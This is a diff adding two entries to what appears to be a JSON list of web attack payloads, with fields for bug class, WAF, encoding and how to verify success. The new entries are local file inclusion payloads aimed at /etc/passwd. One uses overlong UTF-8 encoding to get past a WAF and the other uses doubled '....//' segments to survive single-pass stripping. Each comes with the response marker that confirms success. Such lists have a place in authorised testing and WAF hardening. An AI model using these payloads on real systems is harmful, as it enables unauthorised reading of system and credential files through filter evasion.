@@ -68,5 +68,25 @@
     "encoding": "none",
     "expected_signal": "environment content",
     "verify": "search body for PATH= or env keys"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path parameter",
+    "tech": "unicode",
+    "waf": "generic",
+    "payload": "%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%afetc%c0%afpasswd",
+    "encoding": "overlong-utf8",
+    "expected_signal": "overlong UTF-8 decodes to ../ after WAF inspection and traverses at the backend decoder",
+    "verify": "response contains root: marker; compare plain ../ variant"
+  },
+  {
+    "bug_class": "lfi",
+    "context": "path parameter",
+    "tech": "unicode",
+    "waf": "generic",
+    "payload": "....//....//etc/passwd",
+    "encoding": "none",
+    "expected_signal": "double ../ segment survives single-pass ../ stripping",
+    "verify": "response contains root: marker"
   }
 ]
